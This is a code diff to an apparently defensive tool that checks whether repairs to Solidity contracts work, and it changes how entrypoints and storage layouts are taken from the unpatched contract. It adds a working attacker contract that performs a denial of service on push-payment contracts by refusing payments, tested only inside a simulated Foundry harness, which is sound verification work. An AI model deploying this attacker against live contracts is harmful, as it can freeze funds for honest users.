@@ -659,8 +659,8 @@ def storage_layout(slither_contract) -> list[tuple[str, int, int, int]]:
     return out
 
 
-def _original_layout(path: Path, contract: str, original_source: str):
-    """The unpatched contract's layout, compiled with plain solc.
+def _original_contract(path: Path, contract: str, original_source: str):
+    """The unpatched contract, analysed with plain solc.
 
     Forced to the solc framework: the file sits inside a Foundry project, and left to
     itself crytic-compile builds the whole project -- including the harness being
@@ -675,7 +675,12 @@ def _original_layout(path: Path, contract: str, original_source: str):
     if solc:
         kw["solc"] = str(solc)
     sl = Slither(str(path), **kw)
-    return storage_layout(next(c for c in sl.contracts if c.name == contract))
+    return next(c for c in sl.contracts if c.name == contract)
+
+
+def _original_layout(path: Path, contract: str, original_source: str):
+    """The unpatched contract's storage layout."""
+    return storage_layout(_original_contract(path, contract, original_source))
 
 
 def layout_storage_helper(original, patched) -> str | None:
@@ -1895,6 +1900,67 @@ contract Attacker {
 }
 """
 
+BLOCKING_PAYEE_ATTACKER = _ATTACKER_HEADER + """
+contract Attacker {
+    /// Denial of service by refusing a payment. The contract pays its previous holder --
+    /// the outbid frontrunner, the creditors of a refund loop -- and reverts if that
+    /// payment fails, so a holder that refuses every payment freezes it for everyone.
+    ///
+    /// The exploit is judged by contrast, in two simulated runs that leave no trace (a call
+    /// to ourselves that always reverts, the answer carried out in the revert data): join
+    /// as the payee, then let an honest user act through the same entrypoint with a larger
+    /// stake. It is an exploit only if the honest call is served while we accept payment
+    /// and refused while we refuse it -- the refusal, and nothing else, is what blocks them.
+    bool internal reject;
+
+    function attack(address t, uint256[] memory) external payable returns (bool) {
+        (bool joinedA, bool servedA) = _ask(t, false);
+        (bool joinedR, bool servedR) = _ask(t, true);
+        return joinedA && servedA && joinedR && !servedR;
+    }
+
+    function _ask(address t, bool refusing) internal returns (bool joined, bool served) {
+        (, bytes memory ret) = address(this).call(
+            abi.encodeWithSelector(this.probeBlocking.selector, t, refusing));
+        if (ret.length != 64) return (false, false);
+        (joined, served) = abi.decode(ret, (bool, bool));
+    }
+
+    function probeBlocking(address t, bool refusing) external {
+        require(msg.sender == address(this));
+        reject = false;
+        // Escalating, because joining usually means outbidding someone: the harness's own
+        // setup has already bid 20 ether as an honest user, and a stake that does not
+        // exceed the current one is refused before any payment is attempted.
+        uint256[5] memory stakes = [uint256(0.1 ether), 1 ether, 10 ether, 25 ether, 50 ether];
+        bool joined = false;
+        uint256 stake = 0;
+        for (uint256 i = 0; i < stakes.length && !joined; ++i) {
+            (joined, ) = t.call{value: stakes[i]}(__FUND_CALL__);
+            if (joined) stake = stakes[i];
+        }
+        bool served = false;
+        if (joined) {
+            reject = refusing;
+            address honest = address(0xC0FFEE);
+            _vm(abi.encodeWithSignature("deal(address,uint256)", honest, 1000 ether));
+            _vm(abi.encodeWithSignature("prank(address)", honest));
+            (served, ) = t.call{value: stake * 2}(__FUND_CALL__);
+        }
+        bytes memory out = abi.encode(joined, served);
+        assembly { revert(add(out, 32), mload(out)) }
+    }
+
+    function _vm(bytes memory data) internal {
+        address(uint160(uint256(keccak256("hevm cheat code")))).call(data);
+    }
+
+    receive() external payable { if (reject) revert("refuse"); }
+
+    fallback() external payable { if (reject) revert("refuse"); }
+}
+"""
+
 STALE_BLOCKHASH_ATTACKER = _ATTACKER_HEADER + """
 contract Attacker {
     /// `blockhash(n)` is zero once `n` is more than 256 blocks back. A contract that
@@ -2115,6 +2181,7 @@ ATTACKER_BY_PATTERN: dict[str, tuple[str, ...]] = {
     "vuln.unguarded_initializer":   (ACCESS_CONTROL_ATTACKER,),
     "vuln.replace_weak_randomness": (WEAK_RANDOMNESS_ATTACKER, TIMESTAMP_ATTACKER),
     "vuln.blockhash_window":        (STALE_BLOCKHASH_ATTACKER,),
+    "vuln.pull_over_push":          (BLOCKING_PAYEE_ATTACKER,),
 }
 
 # Which repair decides the actor when a round plans several.
@@ -2134,6 +2201,7 @@ ACTOR_PRIORITY: tuple[str, ...] = (
     "vuln.unguarded_initializer",
     "vuln.replace_weak_randomness",
     "vuln.blockhash_window",
+    "vuln.pull_over_push",
     "vuln.check_return_value",
     "vuln.explicit_overflow_check",
 )
@@ -2532,12 +2600,30 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
     eps = entrypoints(slither_contract) if slither_contract is not None else []
     ctor_args = default_ctor_args(slither_contract) if slither_contract is not None else ""
 
-    mapped = None
+    original = None
     if slither_contract is not None:
         try:
-            mapped = layout_storage_helper(
-                _original_layout(orig_dir / f"{contract}.sol", contract, original_source),
-                storage_layout(slither_contract))
+            original = _original_contract(orig_dir / f"{contract}.sol", contract,
+                                          original_source)
+        except Exception:                                         # noqa: BLE001
+            original = None
+    # The entrypoints are the *original's*. Taken from the patch, a function the patch
+    # adds -- `withdrawOwed()` for a pull-payment repair -- was tested against an original
+    # that has no such function, and its success read as the repair widening what the
+    # contract accepts; and a function the patch removes or renames was never tested at
+    # all, so a repair that deleted `withdraw()` passed. From the original, an added
+    # function is out of scope and a removed one is still called, and refused. Falls back
+    # to the patch's list when the original cannot be analysed, as before.
+    if original is not None:
+        orig_eps = entrypoints(original)
+        if orig_eps:
+            eps = orig_eps
+
+    mapped = None
+    if original is not None:
+        try:
+            mapped = layout_storage_helper(storage_layout(original),
+                                           storage_layout(slither_contract))
         except Exception:                                         # noqa: BLE001
             # The raw sweep is what every harness used before; a layout that cannot be
             # read leaves the comparison exactly as strict as it was.
